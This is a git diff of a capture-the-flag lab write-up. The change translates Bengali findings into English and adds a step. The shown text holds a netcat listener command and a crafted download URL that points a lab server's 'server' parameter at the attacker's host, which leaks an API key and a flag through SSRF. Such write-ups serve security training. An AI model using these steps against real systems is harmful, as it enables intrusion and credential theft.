@@ -72,18 +72,17 @@ nc -lvnp 1234
 http Visit
 
 You can see the perameter go to inspect(Q) of website page and click the Downloads options of website page and refresh the inspect(Q) then you will see the perameter
+
 ```bash
 http://10.48.177.46/download?server=192.168.128.231:1234&id=75482342
 ```
+> When you run this perameter on url you will get access shell in netcat and also saw first flag
 
 **Key Findings from Traceback:**
-* অ্যাপ্লিকেশনের সোর্স কোড পাথ ও স্ট্রাকচার ফাঁস হয়।
-* ইন্টারনাল স্টোরেজ সার্ভিসের সাথে যোগাযোগের **API Key** এবং **Flag 1** পাওয়া যায়।
+*The source code path and structure of the application are exposed.
+* An **API Key** for communicating with the internal storage service, as well as **Flag 1**, are discovered.
 
-> **Flag 1:** `THM{REDACTED}`
-
-![Error Disclosure](PoC/03_error_disclosure.png)
-
+> **Flag 1:** `THM{**************}`
 ---
 
 ## 🌐 3. SSRF Exploitation & Flag 2
